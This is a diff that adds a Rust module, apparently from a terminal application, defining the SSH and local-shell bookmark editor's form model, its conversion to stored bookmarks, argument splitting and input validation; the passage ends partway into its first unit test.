@@ -1,0 +1,1724 @@
+//! The bookmark editor's data model, free of gpui: every field as plain text / bool / enum,
+//! conversion to and from the store's `Bookmark` (unknown fields survive), and validation.
+//! Secrets are not part of the model; the view holds them in masked fields only.
+
+use nekoterm_core::ssh::{valid_host, valid_user};
+use nekoterm_store::Bookmark;
+use nekoterm_store::model::{
+    AuthMethod, InlineHost, JumpHost, LocalSession, PortForward, Proxy, Session, SshSession,
+    default_auth_order,
+};
+use nekoterm_store::util::has_control_chars;
+use std::collections::BTreeMap;
+
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub enum Kind {
+    Ssh,
+    Local,
+    /// A session type this version does not know; shown read-only ("not supported by this
+    /// version"), never connected, never rewritten.
+    Other(String),
+}
+
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum ProxyChoice {
+    None,
+    Socks5,
+    Http,
+    Command,
+}
+
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum FwdKind {
+    Local,
+    Remote,
+    Dynamic,
+}
+
+pub type AuthEntry = (AuthMethod, bool);
+
+#[derive(Clone, Debug, PartialEq)]
+pub struct HopForm {
+    /// Stable id of an inline hop (its secrets live under it); empty for a reference.
+    pub id: String,
+    pub is_ref: bool,
+    pub bookmark_id: String,
+    pub host: String,
+    pub port: String,
+    pub user: String,
+    pub key_path: String,
+    pub use_agent: bool,
+    pub auth: Vec<AuthEntry>,
+}
+
+#[derive(Clone, Debug, PartialEq)]
+pub struct FwdForm {
+    pub name: String,
+    pub kind: FwdKind,
+    pub bind_host: String,
+    pub bind_port: String,
+    pub dest_host: String,
+    pub dest_port: String,
+}
+
+#[derive(Clone, Debug, PartialEq)]
+pub struct FormModel {
+    pub kind: Kind,
+    pub title: String,
+    pub group_id: Option<String>,
+    pub color: String,
+    pub description: String,
+    pub tags: String,
+    // SSH
+    pub host: String,
+    pub port: String,
+    pub username: String,
+    pub auth: Vec<AuthEntry>,
+    pub key_path: String,
+    pub cert_path: String,
+    pub use_agent: bool,
+    pub agent_path: String,
+    pub jumps: Vec<HopForm>,
+    pub proxy: ProxyChoice,
+    pub proxy_host: String,
+    pub proxy_port: String,
+    pub proxy_user: String,
+    pub proxy_command: String,
+    pub keepalive_interval: String,
+    pub keepalive_max: String,
+    pub legacy: bool,
+    pub forwards: Vec<FwdForm>,
+    pub term: String,
+    // shared by SSH and Local
+    pub start_dir: String,
+    pub startup_input: String,
+    pub env: Vec<(String, String)>,
+    // Local
+    pub shell: String,
+    pub args: String,
+    // overrides
+    pub theme_id: Option<String>,
+    pub font_family: String,
+    pub font_size: String,
+    // read-only info for unsupported types
+    pub other_info: Vec<(String, String)>,
+}
+
+pub const ALL_AUTH: [AuthMethod; 3] = [
+    AuthMethod::PublicKey,
+    AuthMethod::Password,
+    AuthMethod::KeyboardInteractive,
+];
+
+pub fn auth_label(a: AuthMethod) -> &'static str {
+    match a {
+        AuthMethod::PublicKey => "Public key",
+        AuthMethod::Password => "Password",
+        AuthMethod::KeyboardInteractive => "Keyboard-interactive",
+    }
+}
+
+pub fn auth_entries(order: &[AuthMethod]) -> Vec<AuthEntry> {
+    let mut v: Vec<AuthEntry> = Vec::new();
+    for a in order {
+        if !v.iter().any(|(x, _)| x == a) {
+            v.push((*a, true));
+        }
+    }
+    for a in ALL_AUTH {
+        if !v.iter().any(|(x, _)| *x == a) {
+            v.push((a, false));
+        }
+    }
+    v
+}
+
+pub fn auth_order(entries: &[AuthEntry]) -> Vec<AuthMethod> {
+    entries
+        .iter()
+        .filter(|(_, on)| *on)
+        .map(|(a, _)| *a)
+        .collect()
+}
+
+pub fn is_loopback_bind(s: &str) -> bool {
+    matches!(s.trim(), "" | "127.0.0.1" | "localhost" | "::1")
+}
+
+fn opt(s: &str) -> Option<String> {
+    let t = s.trim();
+    (!t.is_empty()).then(|| t.to_string())
+}
+
+fn new_hop() -> HopForm {
+    HopForm {
+        id: nekoterm_store::util::new_id(),
+        is_ref: false,
+        bookmark_id: String::new(),
+        host: String::new(),
+        port: "22".into(),
+        user: String::new(),
+        key_path: String::new(),
+        use_agent: true,
+        auth: auth_entries(&default_auth_order()),
+    }
+}
+
+impl HopForm {
+    pub fn new_inline() -> HopForm {
+        new_hop()
+    }
+    pub fn new_ref() -> HopForm {
+        HopForm {
+            id: String::new(),
+            is_ref: true,
+            ..new_hop()
+        }
+    }
+}
+
+impl FwdForm {
+    pub fn new() -> FwdForm {
+        FwdForm {
+            name: String::new(),
+            kind: FwdKind::Local,
+            bind_host: String::new(),
+            bind_port: String::new(),
+            dest_host: String::new(),
+            dest_port: String::new(),
+        }
+    }
+}
+
+impl Default for FwdForm {
+    fn default() -> Self {
+        FwdForm::new()
+    }
+}
+
+impl FormModel {
+    /// A blank form for a new SSH bookmark.
+    pub fn new_ssh(group_id: Option<String>) -> FormModel {
+        FormModel::from_bookmark(&{
+            // The store's default order: password before keyboard-interactive (with a saved
+            // password the login is automatic; a saved password is never fed into a
+            // keyboard-interactive prompt).
+            let mut b = Bookmark::new("", Session::Ssh(SshSession::default()));
+            b.group_id = group_id;
+            b
+        })
+    }
+
+    pub fn from_bookmark(b: &Bookmark) -> FormModel {
+        let mut m = FormModel {
+            kind: Kind::Ssh,
+            title: b.title.clone(),
+            group_id: b.group_id.clone(),
+            color: b.color.clone().unwrap_or_default(),
+            description: b.description.clone(),
+            tags: b.tags.join(", "),
+            host: String::new(),
+            port: "22".into(),
+            username: String::new(),
+            auth: auth_entries(&default_auth_order()),
+            key_path: String::new(),
+            cert_path: String::new(),
+            use_agent: true,
+            agent_path: String::new(),
+            jumps: Vec::new(),
+            proxy: ProxyChoice::None,
+            proxy_host: String::new(),
+            proxy_port: "1080".into(),
+            proxy_user: String::new(),
+            proxy_command: String::new(),
+            keepalive_interval: String::new(),
+            keepalive_max: String::new(),
+            legacy: false,
+            forwards: Vec::new(),
+            term: "xterm-256color".into(),
+            start_dir: String::new(),
+            startup_input: String::new(),
+            env: Vec::new(),
+            shell: String::new(),
+            args: String::new(),
+            theme_id: b.terminal.theme_id.clone(),
+            font_family: b.terminal.font_family.clone().unwrap_or_default(),
+            font_size: b
+                .terminal
+                .font_size
+                .map(|f| format!("{f}"))
+                .unwrap_or_default(),
+            other_info: Vec::new(),
+        };
+        match &b.session {
+            Session::Ssh(s) => {
+                m.host = s.host.clone();
+                m.port = s.port.to_string();
+                m.username = s.username.clone();
+                m.auth = auth_entries(&s.auth_order);
+                m.key_path = s.key_path.clone().unwrap_or_default();
+                m.cert_path = s.certificate_path.clone().unwrap_or_default();
+                m.use_agent = s.use_agent;
+                m.agent_path = s.agent_path.clone().unwrap_or_default();
+                m.jumps = s
+                    .jump_chain
+                    .iter()
+                    .map(|j| match j {
+                        JumpHost::Bookmark { bookmark_id } => HopForm {
+                            bookmark_id: bookmark_id.clone(),
+                            ..HopForm::new_ref()
+                        },
+                        JumpHost::Inline(h) => HopForm {
+                            id: h.id.clone(),
+                            is_ref: false,
+                            bookmark_id: String::new(),
+                            host: h.host.clone(),
+                            port: h.port.to_string(),
+                            user: h.username.clone(),
+                            key_path: h.key_path.clone().unwrap_or_default(),
+                            use_agent: h.use_agent,
+                            auth: auth_entries(&h.auth_order),
+                        },
+                    })
+                    .collect();
+                match &s.proxy {
+                    Some(Proxy::Socks5 {
+                        host,
+                        port,
+                        username,
+                    })
+                    | Some(Proxy::Http {
+                        host,
+                        port,
+                        username,
+                    }) => {
+                        m.proxy = if matches!(s.proxy, Some(Proxy::Socks5 { .. })) {
+                            ProxyChoice::Socks5
+                        } else {
+                            ProxyChoice::Http
+                        };
+                        m.proxy_host = host.clone();
+                        m.proxy_port = port.to_string();
+                        m.proxy_user = username.clone().unwrap_or_default();
+                    }
+                    Some(Proxy::Command { command }) => {
+                        m.proxy = ProxyChoice::Command;
+                        m.proxy_command = command.clone();
+                    }
+                    None => {}
+                }
+                m.keepalive_interval = s
+                    .keepalive_interval_secs
+                    .map(|v| v.to_string())
+                    .unwrap_or_default();
+                m.keepalive_max = s.keepalive_max.map(|v| v.to_string()).unwrap_or_default();
+                m.legacy = s.legacy_algorithms;
+                m.forwards = s
+                    .forwards
+                    .iter()
+                    .map(|f| match f {
+                        PortForward::Local {
+                            name,
+                            bind_host,
+                            bind_port,
+                            dest_host,
+                            dest_port,
+                        }
+                        | PortForward::Remote {
+                            name,
+                            bind_host,
+                            bind_port,
+                            dest_host,
+                            dest_port,
+                        } => FwdForm {
+                            name: name.clone(),
+                            kind: if matches!(f, PortForward::Local { .. }) {
+                                FwdKind::Local
+                            } else {
+                                FwdKind::Remote
+                            },
+                            bind_host: bind_host.clone().unwrap_or_default(),
+                            bind_port: bind_port.to_string(),
+                            dest_host: dest_host.clone(),
+                            dest_port: if *dest_port == 0 {
+                                String::new()
+                            } else {
+                                dest_port.to_string()
+                            },
+                        },
+                        PortForward::Dynamic {
+                            name,
+                            bind_host,
+                            bind_port,
+                        } => FwdForm {
+                            name: name.clone(),
+                            kind: FwdKind::Dynamic,
+                            bind_host: bind_host.clone().unwrap_or_default(),
+                            bind_port: bind_port.to_string(),
+                            dest_host: String::new(),
+                            dest_port: String::new(),
+                        },
+                    })
+                    .collect();
+                m.term = s.term.clone();
+                m.start_dir = s.start_directory.clone().unwrap_or_default();
+                m.startup_input = s.startup_input.clone().unwrap_or_default();
+                m.env = s.env.iter().map(|(k, v)| (k.clone(), v.clone())).collect();
+            }
+            Session::Local(l) => {
+                m.kind = Kind::Local;
+                m.shell = l.shell.clone().unwrap_or_default();
+                m.args = join_args(&l.args);
+                m.start_dir = l.start_directory.clone().unwrap_or_default();
+                m.startup_input = l.startup_input.clone().unwrap_or_default();
+                m.env = l.env.iter().map(|(k, v)| (k.clone(), v.clone())).collect();
+            }
+            other => {
+                m.kind = Kind::Other(other.kind_str());
+                let v = serde_json::to_value(other).unwrap_or_default();
+                let mut info = Vec::new();
+                for (label, key) in [
+                    ("Host", "host"),
+                    ("Port", "port"),
+                    ("User", "username"),
+                    ("Device", "path"),
+                ] {
+                    if let Some(x) = v.get(key) {
+                        let t = match x {
+                            serde_json::Value::String(s) if !s.is_empty() => s.clone(),
+                            serde_json::Value::Number(n) => n.to_string(),
+                            _ => continue,
+                        };
+                        info.push((label.to_string(), t));
+                    }
+                }
+                m.other_info = info;
+            }
+        }
+        m
+    }
+
+    /// Write the form into `b`, keeping every field the form does not own (unknown `extra`
+    /// maps, ...). A form of an unsupported kind changes nothing.
+    pub fn apply_to(&self, b: &mut Bookmark) {
+        if matches!(self.kind, Kind::Other(_)) {
+            return;
+        }
+        b.title = self.title.trim().to_string();
+        b.group_id = self.group_id.clone();
+        let c = self.color.trim();
+        b.color = (!c.is_empty()).then(|| normalize_hex(c).unwrap_or_else(|| c.to_string()));
+        b.description = self.description.clone();
+        b.tags = self
+            .tags
+            .split(',')
+            .map(|t| t.trim().to_string())
+            .filter(|t| !t.is_empty())
+            .collect();
+        b.terminal.theme_id = self.theme_id.clone();
+        b.terminal.font_family = opt(&self.font_family);
+        b.terminal.font_size = self.font_size.trim().parse::<f32>().ok();
+        let env: BTreeMap<String, String> = self
+            .env
+            .iter()
+            .filter(|(k, _)| !k.trim().is_empty())
+            .map(|(k, v)| (k.trim().to_string(), v.clone()))
+            .collect();
+        match self.kind {
+            Kind::Ssh => {
+                let mut s = match std::mem::replace(
+                    &mut b.session,
+                    Session::Local(LocalSession::default()),
+                ) {
+                    Session::Ssh(s) => s,
+                    _ => SshSession::default(),
+                };
+                self.apply_ssh(&mut s, env);
+                b.session = Session::Ssh(s);
+            }
+            Kind::Local => {
+                let mut l = match std::mem::replace(
+                    &mut b.session,
+                    Session::Local(LocalSession::default()),
+                ) {
+                    Session::Local(l) => l,
+                    _ => LocalSession::default(),
+                };
+                l.shell = opt(&self.shell);
+                if let Ok(a) = split_args(&self.args) {
+                    l.args = a;
+                }
+                l.start_directory = opt(&self.start_dir);
+                l.startup_input = opt(&self.startup_input);
+                l.env = env;
+                b.session = Session::Local(l);
+            }
+            Kind::Other(_) => {}
+        }
+    }
+
+    fn apply_ssh(&self, s: &mut SshSession, env: BTreeMap<String, String>) {
+        s.host = self.host.trim().to_string();
+        s.port = self.port.trim().parse().unwrap_or(22);
+        s.username = self.username.trim().to_string();
+        s.auth_order = auth_order(&self.auth);
+        s.key_path = opt(&self.key_path);
+        s.certificate_path = opt(&self.cert_path);
+        s.use_agent = self.use_agent;
+        s.agent_path = opt(&self.agent_path);
+        let old_jumps = std::mem::take(&mut s.jump_chain);
+        s.jump_chain = self
+            .jumps
+            .iter()
+            .map(|h| {
+                if h.is_ref {
+                    return JumpHost::Bookmark {
+                        bookmark_id: h.bookmark_id.clone(),
+                    };
+                }
+                let old = old_jumps.iter().find_map(|j| match j {
+                    JumpHost::Inline(o) if o.id == h.id => Some(o.clone()),
+                    _ => None,
+                });
+                let extra = old.map(|o| o.extra).unwrap_or_default();
+                JumpHost::Inline(InlineHost {
+                    id: h.id.clone(),
+                    host: h.host.trim().to_string(),
+                    port: h.port.trim().parse().unwrap_or(22),
+                    username: h.user.trim().to_string(),
+                    auth_order: auth_order(&h.auth),
+                    key_path: opt(&h.key_path),
+                    use_agent: h.use_agent,
+                    extra,
+                })
+            })
+            .collect();
+        s.proxy = match self.proxy {
+            ProxyChoice::None => None,
+            ProxyChoice::Socks5 => Some(Proxy::Socks5 {
+                host: self.proxy_host.trim().to_string(),
+                port: self.proxy_port.trim().parse().unwrap_or(1080),
+                username: opt(&self.proxy_user),
+            }),
+            ProxyChoice::Http => Some(Proxy::Http {
+                host: self.proxy_host.trim().to_string(),
+                port: self.proxy_port.trim().parse().unwrap_or(8080),
+                username: opt(&self.proxy_user),
+            }),
+            ProxyChoice::Command => Some(Proxy::Command {
+                command: self.proxy_command.trim().to_string(),
+            }),
+        };
+        s.keepalive_interval_secs = self.keepalive_interval.trim().parse().ok();
+        s.keepalive_max = self.keepalive_max.trim().parse().ok();
+        s.legacy_algorithms = self.legacy;
+        s.start_directory = opt(&self.start_dir);
+        s.startup_input = opt(&self.startup_input);
+        s.env = env;
+        s.term = opt(&self.term).unwrap_or_else(|| "xterm-256color".into());
+        // An empty bind field means loopback only (`None`); that rule lives here and nowhere else.
+        s.forwards = self
+            .forwards
+            .iter()
+            .map(|f| {
+                let name = f.name.trim().to_string();
+                let bind_host = opt(&f.bind_host);
+                let bind_port = f.bind_port.trim().parse().unwrap_or(0);
+                let dest_host = f.dest_host.trim().to_string();
+                let dest_port = f.dest_port.trim().parse().unwrap_or(0);
+                match f.kind {
+                    FwdKind::Local => PortForward::Local {
+                        name,
+                        bind_host,
+                        bind_port,
+                        dest_host,
+                        dest_port,
+                    },
+                    FwdKind::Remote => PortForward::Remote {
+                        name,
+                        bind_host,
+                        bind_port,
+                        dest_host,
+                        dest_port,
+                    },
+                    FwdKind::Dynamic => PortForward::Dynamic {
+                        name,
+                        bind_host,
+                        bind_port,
+                    },
+                }
+            })
+            .collect();
+    }
+
+    // ------------------------------------------------- text field access
+
+    /// Text of a form field by id (see `TEXT_IDS` and the list patterns).
+    pub fn get_text(&self, id: &str) -> Option<String> {
+        let t = match id {
+            "title" => &self.title,
+            "color" => &self.color,
+            "description" => &self.description,
+            "tags" => &self.tags,
+            "host" => &self.host,
+            "port" => &self.port,
+            "user" => &self.username,
+            "key_path" => &self.key_path,
+            "cert_path" => &self.cert_path,
+            "agent_path" => &self.agent_path,
+            "proxy_host" => &self.proxy_host,
+            "proxy_port" => &self.proxy_port,
+            "proxy_user" => &self.proxy_user,
+            "proxy_command" => &self.proxy_command,
+            "keepalive_interval" => &self.keepalive_interval,
+            "keepalive_max" => &self.keepalive_max,
+            "start_dir" => &self.start_dir,
+            "startup_input" => &self.startup_input,
+            "term" => &self.term,
+            "shell" => &self.shell,
+            "args" => &self.args,
+            "font_family" => &self.font_family,
+            "font_size" => &self.font_size,
+            _ => return self.list_text(id),
+        };
+        Some(t.clone())
+    }
+
+    pub fn set_text(&mut self, id: &str, v: &str) {
+        let v = v.to_string();
+        match id {
+            "title" => self.title = v,
+            "color" => self.color = v,
+            "description" => self.description = v,
+            "tags" => self.tags = v,
+            "host" => self.host = v,
+            "port" => self.port = v,
+            "user" => self.username = v,
+            "key_path" => self.key_path = v,
+            "cert_path" => self.cert_path = v,
+            "agent_path" => self.agent_path = v,
+            "proxy_host" => self.proxy_host = v,
+            "proxy_port" => self.proxy_port = v,
+            "proxy_user" => self.proxy_user = v,
+            "proxy_command" => self.proxy_command = v,
+            "keepalive_interval" => self.keepalive_interval = v,
+            "keepalive_max" => self.keepalive_max = v,
+            "start_dir" => self.start_dir = v,
+            "startup_input" => self.startup_input = v,
+            "term" => self.term = v,
+            "shell" => self.shell = v,
+            "args" => self.args = v,
+            "font_family" => self.font_family = v,
+            "font_size" => self.font_size = v,
+            _ => self.set_list_text(id, v),
+        }
+    }
+
+    /// Every text field id the current rows need, in display order.
+    pub fn text_ids(&self) -> Vec<String> {
+        let mut v: Vec<String> = [
+            "title",
+            "color",
+            "description",
+            "tags",
+            "host",
+            "port",
+            "user",
+            "key_path",
+            "cert_path",
+            "agent_path",
+            "proxy_host",
+            "proxy_port",
+            "proxy_user",
+            "proxy_command",
+            "keepalive_interval",
+            "keepalive_max",
+            "start_dir",
+            "startup_input",
+            "term",
+            "shell",
+            "args",
+            "font_family",
+            "font_size",
+        ]
+        .iter()
+        .map(|s| s.to_string())
+        .collect();
+        for (i, h) in self.jumps.iter().enumerate() {
+            if !h.is_ref {
+                for f in ["host", "port", "user", "key"] {
+                    v.push(format!("jump.{i}.{f}"));
+                }
+            }
+        }
+        for i in 0..self.forwards.len() {
+            for f in ["name", "bind_host", "bind_port", "dest_host", "dest_port"] {
+                v.push(format!("fwd.{i}.{f}"));
+            }
+        }
+        for i in 0..self.env.len() {
+            v.push(format!("env.{i}.k"));
+            v.push(format!("env.{i}.v"));
+        }
+        v
+    }
+
+    fn list_text(&self, id: &str) -> Option<String> {
+        let mut it = id.split('.');
+        let (list, idx, field) = (it.next()?, it.next()?.parse::<usize>().ok()?, it.next()?);
+        match list {
+            "jump" => {
+                let h = self.jumps.get(idx)?;
+                Some(match field {
+                    "host" => h.host.clone(),
+                    "port" => h.port.clone(),
+                    "user" => h.user.clone(),
+                    "key" => h.key_path.clone(),
+                    _ => return None,
+                })
+            }
+            "fwd" => {
+                let f = self.forwards.get(idx)?;
+                Some(match field {
+                    "name" => f.name.clone(),
+                    "bind_host" => f.bind_host.clone(),
+                    "bind_port" => f.bind_port.clone(),
+                    "dest_host" => f.dest_host.clone(),
+                    "dest_port" => f.dest_port.clone(),
+                    _ => return None,
+                })
+            }
+            "env" => {
+                let (k, v) = self.env.get(idx)?;
+                Some(if field == "k" { k.clone() } else { v.clone() })
+            }
+            _ => None,
+        }
+    }
+
+    fn set_list_text(&mut self, id: &str, v: String) {
+        let mut it = id.split('.');
+        let (Some(list), Some(i), Some(field)) = (
+            it.next(),
+            it.next().and_then(|i| i.parse::<usize>().ok()),
+            it.next(),
+        ) else {
+            return;
+        };
+        match list {
+            "jump" => {
+                if let Some(h) = self.jumps.get_mut(i) {
+                    match field {
+                        "host" => h.host = v,
+                        "port" => h.port = v,
+                        "user" => h.user = v,
+                        "key" => h.key_path = v,
+                        _ => {}
+                    }
+                }
+            }
+            "fwd" => {
+                if let Some(f) = self.forwards.get_mut(i) {
+                    match field {
+                        "name" => f.name = v,
+                        "bind_host" => f.bind_host = v,
+                        "bind_port" => f.bind_port = v,
+                        "dest_host" => f.dest_host = v,
+                        "dest_port" => f.dest_port = v,
+                        _ => {}
+                    }
+                }
+            }
+            "env" => {
+                if let Some(e) = self.env.get_mut(i) {
+                    if field == "k" {
+                        e.0 = v;
+                    } else {
+                        e.1 = v;
+                    }
+                }
+            }
+            _ => {}
+        }
+    }
+}
+
+// ----------------------------------------------------------------- helpers
+
+/// `#abc`, `abc123` or `#AABBCC` to `#aabbcc`.
+pub fn normalize_hex(s: &str) -> Option<String> {
+    let t = s.trim().trim_start_matches('#');
+    if t.len() == 6 && t.chars().all(|c| c.is_ascii_hexdigit()) {
+        Some(format!("#{}", t.to_lowercase()))
+    } else {
+        None
+    }
+}
+
+/// Shell-like split: whitespace separates, single quotes are literal, double quotes allow
+/// `\"` and `\\`, a backslash outside quotes escapes the next character.
+pub fn split_args(s: &str) -> Result<Vec<String>, String> {
+    let mut out = Vec::new();
+    let mut cur = String::new();
+    let mut have = false;
+    let mut chars = s.chars().peekable();
+    while let Some(c) = chars.next() {
+        match c {
+            c if c.is_whitespace() => {
+                if have {
+                    out.push(std::mem::take(&mut cur));
+                    have = false;
+                }
+            }
+            '\'' => {
+                have = true;
+                loop {
+                    match chars.next() {
+                        Some('\'') => break,
+                        Some(x) => cur.push(x),
+                        None => return Err("a single quote is not closed".into()),
+                    }
+                }
+            }
+            '"' => {
+                have = true;
+                loop {
+                    match chars.next() {
+                        Some('"') => break,
+                        Some('\\') if matches!(chars.peek(), Some('"' | '\\')) => {
+                            if let Some(x) = chars.next() {
+                                cur.push(x);
+                            }
+                        }
+                        Some(x) => cur.push(x),
+                        None => return Err("a double quote is not closed".into()),
+                    }
+                }
+            }
+            '\\' => {
+                have = true;
+                match chars.next() {
+                    Some(x) => cur.push(x),
+                    None => return Err("a backslash at the end has nothing to escape".into()),
+                }
+            }
+            x => {
+                have = true;
+                cur.push(x);
+            }
+        }
+    }
+    if have {
+        out.push(cur);
+    }
+    Ok(out)
+}
+
+/// Inverse of [`split_args`] for display: quote what needs it.
+pub fn join_args(args: &[String]) -> String {
+    args.iter()
+        .map(|a| {
+            if !a.is_empty()
+                && !a
+                    .chars()
+                    .any(|c| c.is_whitespace() || matches!(c, '\'' | '"' | '\\'))
+            {
+                a.clone()
+            } else {
+                format!("'{}'", a.replace('\'', "'\\''"))
+            }
+        })
+        .collect::<Vec<_>>()
+        .join(" ")
+}
+
+// -------------------------------------------------------------- validation
+
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum Severity {
+    Error,
+    /// Shown, does not block saving.
+    Warning,
+}
+
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct FieldError {
+    pub id: String,
+    pub message: String,
+    pub severity: Severity,
+}
+
+fn err(id: impl Into<String>, m: impl Into<String>) -> FieldError {
+    FieldError {
+        id: id.into(),
+        message: m.into(),
+        severity: Severity::Error,
+    }
+}
+fn warn(id: impl Into<String>, m: impl Into<String>) -> FieldError {
+    FieldError {
+        id: id.into(),
+        message: m.into(),
+        severity: Severity::Warning,
+    }
+}
+
+fn port_check(id: &str, v: &str, allow_zero: bool, out: &mut Vec<FieldError>) {
+    match v.trim().parse::<u32>() {
+        Ok(p) if p <= 65535 && (allow_zero || p >= 1) => {}
+        _ => out.push(err(
+            id,
+            if allow_zero {
+                "Port must be 0 to 65535 (0 picks a free port)."
+            } else {
+                "Port must be 1 to 65535."
+            },
+        )),
+    }
+}
+
+fn opt_uint(id: &str, v: &str, max: u32, what: &str, out: &mut Vec<FieldError>) {
+    let t = v.trim();
+    if t.is_empty() {
+        return;
+    }
+    match t.parse::<u32>() {
+        Ok(n) if n <= max => {}
+        _ => out.push(err(
+            id,
+            format!("{what} must be a whole number up to {max}, or empty."),
+        )),
+    }
+}
+
+#[cfg(test)]
+pub fn validate_form(m: &FormModel) -> Vec<FieldError> {
+    validate_form_with(m, false)
+}
+
+/// `alias_known`: ssh_config has an entry for the host (so the user name may be left empty).
+pub fn validate_form_with(m: &FormModel, alias_known: bool) -> Vec<FieldError> {
+    let mut out = Vec::new();
+    if matches!(m.kind, Kind::Other(_)) {
+        return out;
+    }
+    if m.title.trim().is_empty() {
+        out.push(err("title", "A title is required."));
+    }
+    let c = m.color.trim();
+    if !c.is_empty() && normalize_hex(c).is_none() {
+        out.push(err("color", "Use a colour like #3b82f6 (six hex digits)."));
+    }
+    let fs = m.font_size.trim();
+    if !fs.is_empty() && !fs.parse::<f32>().is_ok_and(|f| (1.0..=200.0).contains(&f)) {
+        out.push(err(
+            "font_size",
+            "Font size must be 1 to 200, or empty for the default.",
+        ));
+    }
+    // What is typed into a shell or used as a directory is one line of plain text: a start
+    // directory of Ctrl-U + a command + CR would otherwise run that command.
+    for (id, v, what) in [
+        ("start_dir", &m.start_dir, "The start directory"),
+        ("startup_input", &m.startup_input, "The startup input"),
+    ] {
+        if has_control_chars(v) {
+            out.push(err(
+                id,
+                format!("{what} must be one line of plain text (no control characters)."),
+            ));
+        }
+    }
+    // Environment names.
+    let mut seen = std::collections::HashSet::new();
+    for (i, (k, _)) in m.env.iter().enumerate() {
+        let k = k.trim();
+        let id = format!("env.{i}.k");
+        if k.is_empty() {
+            out.push(err(id, "Name the variable."));
+        } else if !k
+            .chars()
+            .next()
+            .is_some_and(|c| c.is_ascii_alphabetic() || c == '_')
+            || !k.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
+        {
+            out.push(err(
+                id,
+                "Use letters, digits and underscores, not starting with a digit.",
+            ));
+        } else if !seen.insert(k.to_string()) {
+            out.push(err(id, "This variable is set twice."));
+        }
+    }
+    match m.kind {
+        Kind::Local => {
+            if let Err(e) = split_args(&m.args) {
+                out.push(err("args", format!("Arguments: {e}.")));
+            }
+        }
+        Kind::Ssh => validate_ssh(m, alias_known, &mut out),
+        Kind::Other(_) => {}
+    }
+    out
+}
+
+fn validate_ssh(m: &FormModel, alias_known: bool, out: &mut Vec<FieldError>) {
+    let host = m.host.trim();
+    if host.is_empty() {
+        out.push(err("host", "A host is required."));
+    } else if !valid_host(host) {
+        out.push(err(
+            "host",
+            "This is not a valid host name or address (no spaces or shell characters).",
+        ));
+    }
+    port_check("port", &m.port, false, out);
+    let user = m.username.trim();
+    if user.is_empty() {
+        // An ssh_config entry for this host can supply it (the bookmark's own value wins when set).
+        if !alias_known {
+            out.push(err("user", "A user name is required."));
+        }
+    } else if !valid_user(user) {
+        out.push(err(
+            "user",
+            "This is not a valid user name (no spaces, control or shell characters).",
+        ));
+    }
+    if auth_order(&m.auth).is_empty() && !m.use_agent {
+        out.push(err("auth", "Enable at least one way to log in."));
+    }
+    opt_uint(
+        "keepalive_interval",
+        &m.keepalive_interval,
+        86_400,
+        "Keepalive interval",
+        out,
+    );
+    opt_uint(
+        "keepalive_max",
+        &m.keepalive_max,
+        1000,
+        "Keepalive count",
+        out,
+    );
+    match m.proxy {
+        ProxyChoice::None => {}
+        ProxyChoice::Command => {
+            if m.proxy_command.trim().is_empty() {
+                out.push(err(
+                    "proxy_command",
+                    "Enter the command that carries the connection, or choose another proxy.",
+                ));
+            }
+        }
+        _ => {
+            let h = m.proxy_host.trim();
+            if h.is_empty() {
+                out.push(err("proxy_host", "A proxy host is required."));
+            } else if !valid_host(h) {
+                out.push(err("proxy_host", "This is not a valid proxy host."));
+            }
+            port_check("proxy_port", &m.proxy_port, false, out);
+            if !m.proxy_user.trim().is_empty() && !valid_user(m.proxy_user.trim()) {
+                out.push(err("proxy_user", "This is not a valid proxy user name."));
+            }
+        }
+    }
+    for (i, h) in m.jumps.iter().enumerate() {
+        if h.is_ref {
+            if h.bookmark_id.is_empty() {
+                out.push(err(
+                    format!("jump.{i}.ref"),
+                    "Choose the saved bookmark to jump through.",
+                ));
+            }
+        } else {
+            if h.host.trim().is_empty() {
+                out.push(err(format!("jump.{i}.host"), "A host is required."));
+            } else if !valid_host(h.host.trim()) {
+                out.push(err(
+                    format!("jump.{i}.host"),
+                    "Not a valid host name or address.",
+                ));
+            }
+            port_check(&format!("jump.{i}.port"), &h.port, false, out);
+            if h.user.trim().is_empty() || !valid_user(h.user.trim()) {
+                out.push(err(
+                    format!("jump.{i}.user"),
+                    "A valid user name is required.",
+                ));
+            }
+            if auth_order(&h.auth).is_empty() && !h.use_agent {
+                out.push(err(
+                    format!("jump.{i}.auth"),
+                    "Enable at least one way to log in.",
+                ));
+            }
+        }
+    }
+    for (i, f) in m.forwards.iter().enumerate() {
+        let id = |n: &str| format!("fwd.{i}.{n}");
+        port_check(&id("bind_port"), &f.bind_port, true, out);
+        let b = f.bind_host.trim();
+        if !b.is_empty() {
+            if b != "*" && !valid_host(b) {
+                out.push(err(id("bind_host"), "Not a valid bind address."));
+            } else if !is_loopback_bind(b) {
+                out.push(warn(
+                    id("bind_host"),
+                    format!(
+                        "{b} is not loopback: other machines on the network can reach this forward."
+                    ),
+                ));
+            }
+        }
+        match f.kind {
+            FwdKind::Local | FwdKind::Remote => {
+                if f.dest_host.trim().is_empty() {
+                    out.push(err(id("dest_host"), "A destination host is required."));
+                } else if !valid_host(f.dest_host.trim()) {
+                    out.push(err(id("dest_host"), "Not a valid destination host."));
+                }
+                port_check(&id("dest_port"), &f.dest_port, false, out);
+            }
+            FwdKind::Dynamic => {}
+        }
+    }
+}
+
+pub fn has_blocking(errs: &[FieldError]) -> bool {
+    errs.iter().any(|e| e.severity == Severity::Error)
+}
+
+pub fn first_blocking(errs: &[FieldError]) -> Option<&FieldError> {
+    errs.iter().find(|e| e.severity == Severity::Error)
+}
+
+/// The errors worth showing now: a field is judged only after the user has edited it, and every
+/// field is judged once Save or Test was pressed. (Blocking decisions use the full list.)
+pub fn visible_errors<'a>(
+    errs: &'a [FieldError],
+    touched: &std::collections::HashSet<String>,
+    attempted: bool,
+) -> Vec<&'a FieldError> {
+    errs.iter()
+        .filter(|e| attempted || touched.contains(&e.id))
+        .collect()
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use serde_json::json;
+
+    #[test]
+    fn untouched_fields_are_not_judged_until_save_or_test_is_pressed() {
+        let errs = vec![err("host", "A host is required."), err("port", "bad port")];
+        let mut touched = std::collections::HashSet::new();
+        assert!(
+            visible_errors(&errs, &touched, false).is_empty(),
+            "a fresh form shows nothing"
+        );
+        touched.insert("title".to_string());
